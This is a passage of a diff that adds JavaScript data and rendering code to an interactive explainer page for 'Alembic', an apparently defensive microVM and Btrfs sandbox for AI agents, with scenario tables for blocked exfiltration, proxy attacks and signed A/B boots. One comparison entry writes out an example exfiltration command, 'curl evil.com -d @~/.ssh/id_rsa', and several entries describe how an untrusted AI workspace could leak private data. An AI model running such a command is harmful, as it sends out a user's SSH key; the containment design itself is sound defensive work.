+      'layer0': { title: 'Layer 0 — Stock Linux 6.18 + KVM + Btrfs', status: 'Reused', color: 'var(--primary)', plain: 'Unmodified Linux drivers, KVM silicon isolation, and Btrfs copy-on-write snapshots.', tech: 'pkgs.linux 6.18 + pkgs.makeModulesClosure (incl. crc32c-cryptoapi) + cloud-hypervisor + virtiofsd + btrfs-progs.' },
+      'verify': { title: 'Off-TCB Verification (crates/alembic-verify)', status: 'Verification', color: 'var(--success)', plain: 'All red-team attacks, Lean differential fuzzers, and the 5-boot QEMU runner live strictly outside the shipping OS core.', tech: 'alembic-verify, alembic-fuzz-diff, and alembic-appliance-selftest binaries.' }
+    };
+    function selectMapNode(id) {
+      selectedMapNode = id;
+      document.querySelectorAll('#holistic-svg .svg-node').forEach(el => el.classList.toggle('selected', el.getAttribute('data-node') === id));
+      const n = MAP_NODES[id];
+      document.getElementById('map-node-detail').innerHTML = `<div class="flex flex-wrap items-center justify-between gap-2"><span class="font-bold">${n.title}</span><span class="px-2 py-0.5 rounded-sm text-xs font-semibold bg-[var(--card)] border border-[var(--border)]" style="color:${n.color}">${n.status}</span></div><p class="text-[var(--muted-foreground)] mode-plain">${n.plain}</p><p class="text-[var(--muted-foreground)] mode-tech">${n.tech}</p>`;
+    }
+
+    const PRIMITIVES = [
+      { name: 'HostPolicy + WorkspaceReq', tag: 'Split Spec', plain: 'Layer 1 owns privacy labels and keys; callers only submit a small task proposal.', tech: 'crates/gatekeeper/src/host_policy.rs (assemble_system_spec) + canonical_json SHA-256 spec_hash.' },
+      { name: 'Read-Only Artifact', tag: 'Immutable Code', plain: 'Frozen read-only app directory built off-host via Nix or pulled from upstream OCI.', tech: 'nix/ffi-image.nix + crates/oci-fetcher -> virtiofsd --readonly + MS_RDONLY.' },
+      { name: 'State Volume', tag: 'Explicit Storage', plain: 'Only persistent writable storage (/var/lib/app), backed by Btrfs snapshots with quotas.', tech: 'crates/state-btrfs (Branchable CAS vs Exclusive single-writer lease, Snapshot.tainted, rewind_volume).' },
+      { name: 'Explicit Pipe', tag: 'Zero Ambient Net', plain: 'MicroVMs have zero NICs and talk only over explicit point-to-point AF_VSOCK channels.', tech: 'AF_VSOCK (CID=2 host, CID>=3 guest, SOCK_CLOEXEC); vmm::assert_zero_nic bans --net.' },
+      { name: 'RAM Secret', tag: 'Volatile Capability', plain: 'Encrypted on disk, AAD-bound to one app, mounted RO in RAM, zero-wiped on exit.', tech: 'crates/secret-broker (ChaCha20Poly1305, /dev/shm tmpfs check, 0o400 O_NOFOLLOW, RAII zero-wipe).' },
+      { name: 'Ephemeral Workspace', tag: 'Pure Transaction', plain: 'Throwaway 0-cap microVM on a CoW branch; exits to outside-in diff preserving taint.', tech: 'run_gated_workspace_with_runtime + alembicctl run (AttachBranch/DetachBranch, diff [Keep/Discard]).' }
+    ];
+    function renderPrimitives() {
+      document.getElementById('primitives-grid').innerHTML = PRIMITIVES.map((p, i) => `<button onclick="selectedPrimitive=${i};renderPrimitives()" class="interactive-card text-left p-3 rounded bg-[var(--content)] border border-[var(--border)] ${i === selectedPrimitive ? 'selected' : ''}"><div class="font-semibold text-xs">${p.name}</div><div class="text-xs text-[var(--primary)] mt-0.5">${p.tag}</div></button>`).join('');
+      const p = PRIMITIVES[selectedPrimitive];
+      document.getElementById('primitive-detail').innerHTML = `<div class="flex items-center justify-between gap-2"><span class="font-bold">${p.name}</span><span class="text-xs px-2 py-0.5 rounded bg-[var(--card)] border border-[var(--border)] text-[var(--primary)]">${p.tag}</span></div><p class="text-[var(--muted-foreground)] mode-plain">${p.plain}</p><p class="text-[var(--muted-foreground)] mode-tech">${p.tech}</p>`;
+    }
+
+    const PROMPT_CMP = [
+      { label: '1. Blast Radius After Yes', agentTag: 'Runs As Your Full User', agentPlain: 'Clicking "Allow Once" on <code>python script.py</code> or <code>npm test</code> runs as <em>you</em>—with access to <code>~/.ssh</code>, browser cookies, and the internet. Subprocesses can silently run <code>curl evil.com -d @~/.ssh/id_rsa</code>.', agentTech: 'Inherits full host UID, ambient filesystem permissions, keyring/agent sockets, and unrestricted outbound TCP/UDP/DNS.', pureTag: 'Hardware Walls Still Hold', purePlain: 'Task boots in a zero-NIC microVM with <strong>only</strong> the single folder copy you mounted and zero admin rights. Even if the approved process is compromised, isolation holds.', pureTech: 'Zero-NIC Cloud Hypervisor microVM, virtiofsd UID squash 65534:65534, 41/41 caps dropped, MS_RDONLY rootfs, AF_VSOCK-only proxies.' },
+      { label: '2. Tool Prefixes vs. Dataflow', agentTag: 'Per-Command Matching', agentPlain: 'Prompts match tool names. Click "Allow Always" on <code>python</code> or <code>curl</code> once, and untrusted input can chain <em>read private file &rarr; send online</em> with no new popup.', agentTech: 'Prefix/regex allowlists are blind to transitive dataflow across subprocesses.', pureTag: 'Whole-Graph Check Before Boot', purePlain: 'Alembic checks the <strong>entire plan graph before boot</strong>. Any path combining <em>untrusted + private + internet</em> is blocked structurally—even across chained boxes.', pureTech: 'Gatekeeper.lean least-fixed-point closure over (untrusted, sensitive, reachable) across mounts, leases, and PipeSpec.' },
+      { label: '3. Real "Undo Everything"', agentTag: 'Hoping git checkout Catches It', agentPlain: 'Agents edit real disk in place. Changes outside git, <code>~/.config</code> tweaks, SQLite writes, or lingering daemons survive reverting the repo.', agentTech: 'No filesystem transaction boundary or process-lifetime wall.', pureTag: 'Zero-Trace CoW Discard', purePlain: 'Runs on an instant copy-on-write branch. When it exits, the VM vanishes (killing all child processes) and Discard leaves literally zero trace.', pureTech: 'Btrfs CoW branch + microVM teardown + host-side O_NOFOLLOW diff_branch.' },
+      { label: '4. Where They Overlap (Honest)', agentTag: 'Approval Fatigue on Diffs', agentPlain: 'Big diffs are tiring to audit. Clicking Allow blindly can let subtle bugs or backdoors slip in.', agentTech: 'Neither permission prompts nor outside-in diffs solve semantic review of 40-file diffs.', pureTag: 'Same Fatigue, Smaller Blast Radius', purePlain: 'Alembic faces the same habit on huge diffs—but keeps AI-edited folders marked <em>Untrusted</em> by default unless you explicitly declassify.', pureTech: 'CommitBranch writes Integrity::Untrusted to HostPolicyStore before advancing HEAD (propagated onto Snapshot.tainted).' }
+    ];
+    function renderPromptCmp() {
+      document.getElementById('prompt-cmp-tabs').innerHTML = PROMPT_CMP.map((item, i) => `<button onclick="selectedPromptCmp=${i};renderPromptCmp()" class="pill-btn px-3 py-1.5 rounded border border-[var(--border)] bg-[var(--content)] font-medium ${i === selectedPromptCmp ? 'active' : 'text-[var(--muted-foreground)]'}">${item.label}</button>`).join('');
+      const item = PROMPT_CMP[selectedPromptCmp];
+      document.getElementById('prompt-cmp-detail').innerHTML = `
+        <div class="p-4 rounded bg-[var(--content)] border border-[var(--border)] space-y-2"><div class="flex flex-wrap items-center justify-between gap-2"><span class="font-bold text-xs uppercase tracking-wide text-[var(--error)]">Allow Once / Allow Always</span><span class="px-2 py-0.5 rounded-sm text-xs bg-[var(--card)] border border-[var(--border)] text-[var(--error)] font-medium">${item.agentTag}</span></div><p class="text-[var(--muted-foreground)] mode-plain leading-relaxed">${item.agentPlain}</p><p class="text-[var(--muted-foreground)] mode-tech leading-relaxed">${item.agentTech}</p></div>
+        <div class="p-4 rounded bg-[var(--content)] border border-[var(--border)] space-y-2"><div class="flex flex-wrap items-center justify-between gap-2"><span class="font-bold text-xs uppercase tracking-wide text-[var(--success)]">Alembic (OS-level isolation)</span><span class="px-2 py-0.5 rounded-sm text-xs bg-[var(--card)] border border-[var(--border)] text-[var(--success)] font-medium">${item.pureTag}</span></div><p class="text-[var(--muted-foreground)] mode-plain leading-relaxed">${item.purePlain}</p><p class="text-[var(--muted-foreground)] mode-tech leading-relaxed">${item.pureTech}</p></div>`;
+    }
+
+    const GK_SCENARIOS = [
+      { label: 'Safe Offline Draft', verdict: 'ADMIT', graph: '[Untrusted AI WS] --(branch_commit)--> [Sensitive Notes Vol]  |  Egress: NONE', plain: 'Safe with zero network exit. Edits stay on a tainted temporary branch until you review.', tech: 'ws=(untrusted=true, sensitive=true, reachable=true), egress=None -> admitted, workspace_untrusted=true.' },
+      { label: 'Direct Exfil Attempt', verdict: 'DENY', graph: '[Untrusted AI WS] --(ro)--> [Sensitive Bank/Notes] + [Egress: UNRESTRICTED]', plain: 'Denied before boot (untrusted + sensitive + unrestricted egress). No branch or VM created.', tech: 'DenyReason::ExfiltrationUnrestrictedEgress.' },
+      { label: '2-Hop Pipe Laundering', verdict: 'DENY', graph: '[Untrusted WS (none)] <--(vsock)--> [Trusted Helper (unrestricted)] --(ro)--> [Secret]', plain: 'Denied. Taint propagates across pipes to the online helper.', tech: 'Monotone fixed-point closure propagates untrusted & reachable across bidirectional PipeSpec.' },
+      { label: 'Planner Trust Spoofing', verdict: 'DENY', graph: '[Planner Sock] sends { integrity: Trusted, egress: Restricted } -> [Sensitive Notes]', plain: 'Denied. Control API forces Untrusted on the Planner socket and rejects HostPolicy downgrades.', tech: 'handle_request_as(ClientRole::Planner) forces workspace.integrity = Untrusted.' },
+      { label: 'Path Traversal ID ("../escape")', verdict: 'DENY', graph: '[WS id="../escape"] -> Gatekeeper Floor', plain: 'BLOCKED at policy floor in both Rust and Lean.', tech: 'alembic_gatekeeper::validate_id == Gatekeeper.lean::isValidId.' },
+      { label: 'Signed vs Forged Override', verdict: 'CONDITIONAL', graph: '[Hotfix WS (sensitive + unrestricted)] + [OverrideGrant: Ed25519 Sig]', plain: 'Only an unexpired human Ed25519 signature from a host-trusted key passes.', tech: 'admit_workspace_with_keys checks verify_strict with domain alembic-override-v1:.' }
+    ];
+    function renderGk() {
+      document.getElementById('gk-scenarios').innerHTML = GK_SCENARIOS.map((s, i) => `<button onclick="selectedGk=${i};renderGk()" class="pill-btn px-3 py-1.5 rounded border border-[var(--border)] bg-[var(--content)] text-xs font-medium ${i === selectedGk ? 'active' : 'text-[var(--muted-foreground)]'}">${s.label}</button>`).join('');
+      const s = GK_SCENARIOS[selectedGk], c = s.verdict === 'ADMIT' ? 'var(--success)' : s.verdict === 'DENY' ? 'var(--error)' : 'var(--warning)';
+      document.getElementById('gk-output').innerHTML = `<div class="flex flex-wrap items-center justify-between gap-2"><span class="font-bold">${s.label}</span><span class="px-2.5 py-0.5 rounded-sm text-xs font-bold border border-[var(--border)] bg-[var(--card)]" style="color:${c}">${s.verdict}</span></div><pre class="p-2.5 rounded bg-[var(--card)] border border-[var(--border)] text-xs overflow-x-auto">${s.graph}</pre><p class="text-[var(--muted-foreground)] mode-plain">${s.plain}</p><p class="text-[var(--muted-foreground)] mode-tech">${s.tech}</p>`;
+    }
+
+    const VM_WALLS = [
+      { name: 'Read-Only Rootfs', test: 'write to /etc returns EROFS', plain: 'App binaries are frozen read-only on host and inside the VM.', tech: 'virtiofsd --readonly --sandbox=namespace + guest MS_RDONLY.' },
+      { name: 'Zero Virtual NICs', test: 'raw outbound connect returns ENETUNREACH', plain: 'No virtual Ethernet or Wi-Fi exists inside the VM.', tech: 'vmm::assert_zero_nic bans --net; traffic traverses AF_VSOCK only.' },
+      { name: '0-Cap UID-65534 Guest', test: 'uid=65534 CapEff=0 CapBnd=0', plain: 'Untrusted apps run as nobody (65534) with 41/41 caps dropped and SOCK_CLOEXEC.', tech: 'virtiofsd UID/GID squash + PR_SET_DUMPABLE=0 + PR_CAPBSET_DROP(0..=40) + NO_NEW_PRIVS.' },
+      { name: 'Active cgroup v2 & squota', test: 'CGROUP_ACTIVE=1 · SQUOTA_ENOSPC=1', plain: 'Real CPU/RAM/PID limits (no EBUSY) and 4 MiB runaway branch hits ENOSPC cleanly.', tech: 'init.scope holds PID 1; mkfs.btrfs -O squota + delete -c + qgroup destroy.' },
+      { name: 'Host Process Hygiene', test: 'SIGKILL cleanup leaves zero orphans', plain: 'Hard-killing daemons leaves zero zombies, sockets, or corrupted state.', tech: 'SpawnGuard RAII rollback, 0o700 runtime_dir, Stdio::null(), 4 MiB bounded serial.log.' },
+      { name: 'Declarative Kernel Modules', test: 'zero hardcoded .ko.xz', plain: 'Kernel updates pull module dependencies declaratively.', tech: 'nix/lib-initramfs.nix uses pkgs.makeModulesClosure + modprobe --show-depends.' }
+    ];
+    function renderVmWalls() {
+      document.getElementById('vm-walls-grid').innerHTML = VM_WALLS.map((w, i) => `<button onclick="selectedWall=${i};renderVmWalls()" class="interactive-card text-left p-3 rounded bg-[var(--content)] border border-[var(--border)] ${i === selectedWall ? 'selected' : ''}"><div class="font-semibold text-xs">${w.name}</div><div class="text-xs text-[var(--success)] mt-1 truncate">${w.test}</div></button>`).join('');
+      const w = VM_WALLS[selectedWall];
+      document.getElementById('vm-wall-detail').innerHTML = `<div class="flex flex-wrap items-center justify-between gap-2"><span class="font-bold">${w.name}</span><span class="text-xs font-mono text-[var(--success)]">${w.test}</span></div><p class="text-[var(--muted-foreground)] mode-plain">${w.plain}</p><p class="text-[var(--muted-foreground)] mode-tech">${w.tech}</p>`;
+    }
+
+    let cow = { head: 'S0', volIntegrity: 'Trusted', snapshots: [{ id: 'S0', tainted: false }], branches: [], retained: [], log: 'Volume "notes" (Branchable, Trusted) initialized at HEAD = S0.' };
+    function cowReset() { cow = { head: 'S0', volIntegrity: 'Trusted', snapshots: [{ id: 'S0', tainted: false }], branches: [], retained: [], log: 'Reset: Volume "notes" (Branchable, Trusted) at HEAD = S0.' }; renderCow(); }
+    function cowAction(act) {
+      if (act === 'branch1') { if (!cow.branches.some(b => b.id === 'ws-1')) cow.branches.push({ id: 'ws-1', base: cow.head, tainted: true }); cow.log = `branch_rw("notes", "${cow.head}", "ws-1") -> attached_pid live, tainted=true.`; }
+      else if (act === 'branch2') { if (!cow.branches.some(b => b.id === 'ws-2')) cow.branches.push({ id: 'ws-2', base: cow.head, tainted: false }); cow.log = 'branch_rw("notes", "' + cow.head + '", "ws-2") -> concurrent CoW branch created.'; }
+      else if (act === 'commit1') {
+        const i = cow.branches.findIndex(b => b.id === 'ws-1');
+        if (i === -1) cow.log = 'Create ws-1 first.';
+        else { cow.branches.splice(i, 1); cow.head = 'S1'; cow.volIntegrity = 'Untrusted'; if (!cow.snapshots.some(s => s.id === 'S1')) cow.snapshots.push({ id: 'S1', tainted: true }); cow.log = 'ws-1: HostPolicy set Untrusted FIRST -> scan_hostile clean -> seal_ro(S1, tainted=true) -> CAS(S0 -> S1) committed.'; }
+      } else if (act === 'commit2') {
+        const i = cow.branches.findIndex(b => b.id === 'ws-2');
+        if (i === -1) cow.log = 'Create ws-2 first.';
+        else if (cow.head === 'S0') { cow.branches.splice(i, 1); cow.head = 'S2'; cow.snapshots.push({ id: 'S2', tainted: false }); cow.log = 'ws-2 committed to S2 (commit ws-1 first to see conflict).'; }
+        else { cow.branches.splice(i, 1); if (!cow.retained.some(r => r.id === 'S2')) cow.retained.push({ id: 'S2' }); cow.log = 'CasConflict. HEAD remains S1; S2 retained read-only.'; }
+      } else if (act === 'symlink') { cow.log = 'HostileEntry. Chained symlink escape detected by 40-hop lexical resolver; commit rejected.'; }
+      else if (act === 'crash') { const n = cow.branches.length; cow.branches = []; cow.log = `Power cut -> swept .tmp.*, dropped ${n} uncommitted branch(es), cleared dead attached_pid & 0-byte locks.`; }
+      else if (act === 'rewind') {
+        const t = cow.snapshots.find(s => s.tainted);
+        if (!t) cow.log = 'Commit tainted ws-1 first.';
+        else { cow.head = t.id; cow.volIntegrity = 'Untrusted'; cow.log = `RewindVolume -> ${t.id} (tainted=true): HostPolicy forced Untrusted BEFORE updating HEAD.`; }
+      }
+      renderCow();
+    }
+    function renderCow() {
+      const snaps = cow.snapshots.map(s => `${s.id} (${s.tainted ? 'RO·tainted' : 'RO'})`).join(', ');
+      const ic = cow.volIntegrity === 'Trusted' ? 'var(--success)' : 'var(--warning)';
+      document.getElementById('cow-state').innerHTML = `
+        <div class="p-3 rounded bg-[var(--card)] border border-[var(--border)]"><div class="text-[var(--muted-foreground)]">HEAD &amp; Policy</div><div class="font-mono font-bold text-sm mt-1"><span class="text-[var(--success)]">${cow.head}</span> · <span style="color:${ic}">${cow.volIntegrity}</span></div><div class="text-[var(--muted-foreground)] mt-1">${snaps}</div></div>
+        <div class="p-3 rounded bg-[var(--card)] border border-[var(--border)]"><div class="text-[var(--muted-foreground)]">Writable Branches</div><div class="font-mono mt-1">${cow.branches.length ? cow.branches.map(b => `${b.id} (${b.base}${b.tainted ? ', tainted' : ''})`).join('<br/>') : '<span class="text-[var(--muted-foreground)]">none</span>'}</div></div>
+        <div class="p-3 rounded bg-[var(--card)] border border-[var(--border)]"><div class="text-[var(--muted-foreground)]">Retained Conflicts</div><div class="font-mono text-[var(--warning)] mt-1">${cow.retained.length ? cow.retained.map(r => `${r.id} (RO)`).join('<br/>') : '<span class="text-[var(--muted-foreground)]">none</span>'}</div></div>`;
+      document.getElementById('cow-log').textContent = cow.log;
+    }
+
+    const ATTACKS = [
+      { label: 'Raw IP (127.0.0.1)', layer: 'Egress Proxy', code: '403 Forbidden', plain: 'Rejects IPv4/IPv6 and octal/hex/integer IPs before DNS.', tech: 'normalize_domain_host rejects IPs & numeric TLDs with 0 DNS calls.' },
+      { label: 'DNS Rebinding', layer: 'Egress Proxy', code: '403 SSRF', plain: 'Host resolves DNS itself and blocks private/metadata IPs.', tech: 'is_public_routable_ip blocks RFC1918, CGNAT, 169.254/16, ULA, Teredo.' },
+      { label: '302 Redirect -> evil.com', layer: 'Egress Proxy', code: '403 Forbidden', plain: 'Blocks 3xx Location targets outside the allowlist.', tech: 'is_redirect_location_allowed blocks disallowed/multi-Location headers.' },
+      { label: 'CL.0 Smuggling', layer: 'Both Proxies', code: 'Preserved / Blocked', plain: 'Prevents stripping Content-Length via Connection: header.', tech: 'is_hop_by_hop protects content-length, transfer-encoding, host.' },
+      { label: 'Ingress Traversal', layer: 'Ingress Proxy', code: '400 Bad Request', plain: 'Blocks .. and %2e%2e before opening AF_VSOCK.', tech: 'parse_and_validate_target rejects .., ., //, \\, %2e/%2f/%5c.' },
+      { label: 'Cross-Consumer Secret', layer: 'Secret Broker', code: 'AEAD Auth Fail', plain: 'Swapping encrypted vault files on disk fails authentication.', tech: 'ChaCha20Poly1305 binds AAD <secret_id>\\0<consumer_id>.' },
+      { label: 'OCI Tar & Confused Deputy', layer: 'OCI Fetcher', code: 'Denied / Rejected', plain: 'Blocks fetching into Private/Trusted folders, wipes stale rootfs/, counts whiteouts, rejects symlink chains.', tech: 'verify_cache_volume_labels + unpack_oci_tar 40-hop symlink check.' }
+    ];
+    function renderAttacks() {
+      document.getElementById('attack-buttons').innerHTML = ATTACKS.map((a, i) => `<button onclick="selectedAttack=${i};renderAttacks()" class="pill-btn px-3 py-1.5 rounded border border-[var(--border)] bg-[var(--content)] font-medium ${i === selectedAttack ? 'active' : 'text-[var(--muted-foreground)]'}">${a.label}</button>`).join('');
+      const a = ATTACKS[selectedAttack];
+      document.getElementById('attack-result').innerHTML = `<div class="flex flex-wrap items-center justify-between gap-2"><span class="font-bold">${a.label}</span><div class="flex gap-2 text-xs"><span class="px-2 py-0.5 rounded bg-[var(--card)] border border-[var(--border)] text-[var(--primary)]">${a.layer}</span><span class="px-2 py-0.5 rounded bg-[var(--card)] border border-[var(--border)] text-[var(--error)] font-mono">${a.code}</span></div></div><p class="text-[var(--muted-foreground)] mode-plain">${a.plain}</p><p class="text-[var(--muted-foreground)] mode-tech">${a.tech}</p>`;
+    }
+
+    const AB_BOOTS = [
+      { boot: 'Boot 1', kind: 'CONFIRMED + SELFTEST', active: 'Slot A (gen-1, v1, sv=1)', pending: 'Stages signed Slot B (sv=2)', data: 'CGROUP_ACTIVE=1 · NONROOT=1 · SQUOTA_ENOSPC=1', plain: 'Verifies Slot A signature, proves live strict cgroups, 0-cap guest, and squota ENOSPC, rejects forged upgrades, installs signed Gen 2.', tech: 'select_and_verify_slot checks /etc/alembic/ab-verifying-key.hex + ab-min-security-version.' },
+      { boot: 'Boot 2', kind: 'TRIAL (CRASHES)', active: 'Slot A (standby)', pending: 'Trying Slot B (tries 1 -> 0)', data: 'userdata untouched', plain: 'Gen 2 gets one trial boot and powers off BEFORE confirming. Slot A remains intact.', tech: 'Decrements remaining_tries and fsyncs BEFORE exec of slots/b/gen.' },
+      { boot: 'Boot 3', kind: 'ROLLED BACK', active: 'Slot A (gen-1, sv=1)', pending: 'failed_slot=B -> stages Gen 3 (sv=3)', data: 'hello.txt preserved.', plain: 'Auto-rolls back to Slot A with zero data loss and stages signed Gen 3.', tech: 'BootDecision::RolledBack { slot: A, failed_slot: B }.' },
+      { boot: 'Boot 4', kind: 'TRIAL (CONFIRMED)', active: 'Promotes Slot B (gen-3, sv=3)', pending: 'Cleared · min_sv -> 3', data: 'hello.txt preserved.', plain: 'Healthy Gen 3 calls ConfirmBoot(B) and raises anti-downgrade floor to sv=3.', tech: 'confirm_boot(Slot::B) flips active_slot=B, min_security_version=max(min_sv, 3).' },
+      { boot: 'Boot 5', kind: 'CONFIRMED + FLOOR CHECK', active: 'Slot B (gen-3, sv=3)', pending: 'sv=1 StageUpgrade DENIED', data: 'Preserved across 5 boots.', plain: 'Reboots into Gen 3 and proves old gen-1 (sv=1) is rejected as a downgrade.', tech: 'All 5 boots verified live via nix run .#appliance-qemu-test.' }
+    ];
+    function abStep(d) { currentAb = Math.max(0, Math.min(AB_BOOTS.length - 1, currentAb + d)); renderAb(); }
+    function renderAb() {
+      document.getElementById('ab-stepper').innerHTML = AB_BOOTS.map((b, i) => `<button onclick="currentAb=${i};renderAb()" class="pill-btn px-2.5 py-1 rounded border border-[var(--border)] bg-[var(--card)] font-medium ${i === currentAb ? 'active' : 'text-[var(--muted-foreground)]'}">${b.boot}: ${b.kind}</button>`).join('');
+      const b = AB_BOOTS[currentAb];
+      document.getElementById('ab-view').innerHTML = `
+        <div class="p-3 rounded bg-[var(--card)] border border-[var(--border)]"><div class="text-[var(--muted-foreground)]">Decision</div><div class="font-bold text-[var(--primary)] mt-1">${b.kind}</div></div>
+        <div class="p-3 rounded bg-[var(--card)] border border-[var(--border)]"><div class="text-[var(--muted-foreground)]">Slots</div><div class="font-mono mt-1">${b.active}<br/><span class="text-[var(--muted-foreground)]">${b.pending}</span></div></div>
+        <div class="p-3 rounded bg-[var(--card)] border border-[var(--border)]"><div class="text-[var(--muted-foreground)]">Btrfs &amp; Checks</div><div class="font-mono text-[var(--success)] mt-1">${b.data}</div></div>`;
+      document.getElementById('ab-explain').innerHTML = `<p class="text-[var(--muted-foreground)] mode-plain">${b.plain}</p><p class="text-[var(--muted-foreground)] mode-tech">${b.tech}</p>`;
+    }
+
+    const UX_STEPS = [
+      { label: '1. Label Once', plain: 'Photos = Sensitive, oci-cache = Public + Untrusted. Stored in host_policy.json—AI cannot downgrade.', tech: 'alembicctl label -> Operator SetVolumeLabels on /run/alembic/control.sock.' },
+      { label: '2. Ask One Prompt', plain: '"Check bank, dedupe Photos, find Steam sales." Combined room triggers Lethal Trifecta and blocks.', tech: 'Untrusted + Sensitive + Unrestricted -> denied before branch/VM.' },
+      { label: '3. Split Into 3 Boxes', plain: 'Bank RO connector (no web), Photos CoW branch (offline), Steam search (web only, no private data).', tech: 'Submitted over /run/alembic/planner.sock (forced Untrusted).' },
+      { label: '4. Outside-In Keep/Undo', plain: 'Diff shown alongside [Keep / Discard]; AI output stays Untrusted unless explicitly declassified.', tech: 'AttachBranch -> run -> DetachBranch -> DiffBranch -> policy-first CommitBranch.' }
+    ];
+    function renderUxSteps() {
+      document.getElementById('ux-steps').innerHTML = UX_STEPS.map((u, i) => `<button onclick="selectedUxStep=${i};renderUxSteps()" class="pill-btn px-3 py-1.5 rounded border border-[var(--border)] bg-[var(--card)] font-medium ${i === selectedUxStep ? 'active' : 'text-[var(--muted-foreground)]'}">${u.label}</button>`).join('');
+      const u = UX_STEPS[selectedUxStep];
+      document.getElementById('ux-detail').innerHTML = `<div class="font-bold">${u.label}</div><p class="text-[var(--muted-foreground)] mode-plain">${u.plain}</p><p class="text-[var(--muted-foreground)] mode-tech">${u.tech}</p>`;
+    }
+
+    const ASSUMPTIONS = [
+      { title: '1. MicroVM RAM / Latency / GUI', risk: 'High · Stage 3 UX', assumption: 'One microVM per app/task is light enough daily.', attack: '256 MiB x 15 apps ≈ 4 GiB; Wayland, GPU, and audio forwarding is substantial multi-year work.', mitigation: 'Benchmark smaller VMs (64–128 MiB) with KSM/ballooning; design Wayland/portal boundaries before adding GUI.' },
+      { title: '2. Outside-In Diffs Stop Poisoning', risk: 'High · Security UX', assumption: 'Diff + [Keep/Discard] catches untrusted edits.', attack: 'Approval fatigue on 40-file diffs or binary SQLite deltas.', mitigation: 'AI taint propagates onto Branch & Snapshot; diff-bound attestation still open.' },
+      { title: '3. Taint vs Override Fatigue', risk: 'High · Usability', assumption: 'Blocking Trifecta won\'t break daily workflows.', attack: 'Constant Ed25519 overrides train users to rubber-stamp.', mitigation: 'Planner forced Untrusted; split-task decomposition patterns next.' },
+      { title: '4. Upstream-Only Apps', risk: 'Medium · Maintainability', assumption: 'OCI / cache.nixos.org / Flatpak avoids shadow nixpkgs.', attack: 'Rolling kernels and custom HTTP/tar parsers are still distro tax.', mitigation: 'makeModulesClosure done; swap bespoke HTTP/tar for hyper+rustls+tar+flate2 next.' },
+      { title: '5. Lean 4 Proofs Guarantee Security', risk: 'Critical · Proof Boundary', assumption: 'Formal proofs cover end-to-end security.', attack: 'Proof-Boundary Inversion: most severe bugs occur in unverified glue outside Lean.', mitigation: 'Harnesses kept separate from Layer 1; validate_id unified in Rust and Lean; merging dual JSON stores is open work.' },
+      { title: '6. Signed A/B Protects Integrity', risk: 'High · Disk Tampering', assumption: 'Ed25519 slots on Btrfs guarantee trusted boots.', attack: 'Offline disk attackers can alter unsigned boot_state.json.', mitigation: 'Pinned ab-min-security-version + fail-closed missing state; TPM/Secure Boot next.' }
+    ];
+    function renderAssumptions() {
+      document.getElementById('assumptions-grid').innerHTML = ASSUMPTIONS.map((a, i) => `<button onclick="selectedAssumption=${i};renderAssumptions()" class="interactive-card text-left p-3 rounded bg-[var(--content)] border border-[var(--border)] ${i === selectedAssumption ? 'selected' : ''}"><div class="font-semibold text-xs">${a.title}</div><div class="text-xs text-[var(--error)] mt-1">${a.risk}</div></button>`).join('');
+      const a = ASSUMPTIONS[selectedAssumption];
+      document.getElementById('assumption-detail').innerHTML = `<div class="flex flex-wrap items-center justify-between gap-2"><span class="font-bold text-base">${a.title}</span><span class="px-2 py-0.5 rounded-sm text-xs font-semibold bg-[var(--card)] border border-[var(--border)] text-[var(--error)]">${a.risk}</span></div><div class="p-3 rounded bg-[var(--card)] border border-[var(--border)]"><div class="text-xs font-semibold text-[var(--muted-foreground)] uppercase">Assumption</div><p class="mt-1">${a.assumption}</p></div><div class="p-3 rounded bg-[var(--card)] border border-[var(--border)]"><div class="text-xs font-semibold text-[var(--error)] uppercase">Steel-Man Attack</div><p class="mt-1 text-[var(--muted-foreground)]">${a.attack}</p></div><div class="p-3 rounded bg-[var(--card)] border border-[var(--border)]"><div class="text-xs font-semibold text-[var(--success)] uppercase">Status &amp; Mitigation</div><p class="mt-1 text-[var(--muted-foreground)]">${a.mitigation}</p></div>`;
+    }
+
+    const COMPONENTS = [
+      ['gatekeeper', 'Layer 1', 'implemented', 'Policy engine, HostPolicy store, Ed25519 overrides, and Lean 4 model with differential tests.'],
+      ['state-btrfs', 'Layer 1', 'implemented', 'Btrfs CoW snapshots, squota, host-side diff, CAS commit, taint tracking, rewind, and live attach locks.'],
+      ['ab-boot / appliance-init', 'Layer 1', 'implemented', 'Pure-Rust PID 1, Ed25519-signed A/B slots, pinned minimum security version, and QEMU rollback tests.'],
+      ['vmm / guest-shim', 'Layer 1–2', 'implemented', 'Cloud Hypervisor + UID-squashed virtiofsd, cgroup v2 limits, zero NICs, 0-cap uid=65534 guest.'],
+      ['secret-broker', 'Layer 1', 'implemented', 'ChaCha20-Poly1305 AEAD storage with AAD binding, RAM-only mounts, and Drop zeroing.'],
+      ['control-api', 'Layer 1', 'implemented', 'Tiered Operator/Planner Unix sockets with SO_PEERCRED auth and host-owned policy assembly.'],
+      ['egress-proxy / ingress-proxy', 'Layer 2', 'prototype', 'AF_VSOCK HTTP proxies with IP/SSRF/redirect/traversal/CL.0 checks; planned move to hyper + rustls.'],
+      ['alembicctl', 'Layer 3', 'prototype', 'JSON-capable CLI wrapping Control API; VM spawning still runs client-side.'],
+      ['oci-fetcher', 'Layer 2–3', 'prototype', 'Isolated Fetcher Box pulling upstream OCI images over local HTTP; TLS and audited tar crates not wired yet.'],
+      ['Single atomic metadata store', 'Layer 1', 'planned', 'Merge catalog.json and host_policy.json into one atomic store to eliminate cross-file crash windows.'],
+      ['Lean model sync', 'Verification', 'planned', 'Model newer runtime transitions (branch taint, attached_pid, rewind_volume, rollback_pending) in Lean 4.'],
+      ['Hardware TPM / Secure Boot', 'Hardware', 'planned', 'Replace development signing seed with offline release keys and hardware monotonic counters.'],
+      ['Desktop GUI (Wayland / GPU)', 'Layer 3', 'planned', 'Headless prototype only today; display, audio, clipboard, and GPU forwarding are not built yet.']
+    ];
+    let currentStatusFilter = 'all';
+    function renderStatus() {
+      const filters = [
+        { id: 'all', label: 'All' },
+        { id: 'implemented', label: 'Implemented' },
+        { id: 'prototype', label: 'Prototype' },
+        { id: 'planned', label: 'Not built' }
+      ];
+      document.getElementById('status-filters').innerHTML = filters.map(f =>
+        `<button onclick="currentStatusFilter='${f.id}';renderStatus()" class="pill-btn px-2.5 py-1 rounded-md border border-[var(--border)] bg-[var(--content)] font-medium ${f.id === currentStatusFilter ? 'active' : 'text-[var(--muted-foreground)]'}">${f.label}</button>`
+      ).join('');
+      const rows = currentStatusFilter === 'all' ? COMPONENTS : COMPONENTS.filter(c => c[2] === currentStatusFilter);
+      const badge = s => s === 'implemented'
